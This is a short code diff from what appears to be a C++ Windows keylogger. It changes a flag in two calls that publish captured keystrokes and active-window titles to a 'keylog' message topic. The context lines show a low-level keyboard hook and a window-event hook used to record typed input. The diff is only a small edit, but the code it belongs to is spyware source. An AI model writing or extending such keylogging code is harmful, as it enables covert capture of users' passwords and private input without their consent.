@@ -80,7 +80,7 @@ void KeyLogger::log_keystroke(int key) {
         else if (key >= '0' && key <= '9') 											tmp = char(key);
         else																		tmp = "[" + std::to_string(key) + "]";
     
-    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)tmp.c_str(), tmp.size(), 0);
+    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)tmp.c_str(), tmp.size(), true);
 }
 LRESULT CALLBACK KeyLogger::keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (m_instance && nCode >= 0 && wParam == WM_KEYDOWN) {
@@ -105,5 +105,5 @@ void CALLBACK KeyLogger::winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwn
     
     std::string payload = "\n[ " + res + " ]\n";
     if (res == "Task Switching") return; // Ignore Alt+Tab window
-    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)payload.c_str(), payload.size(), 0);
+    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)payload.c_str(), payload.size(), true);
 }
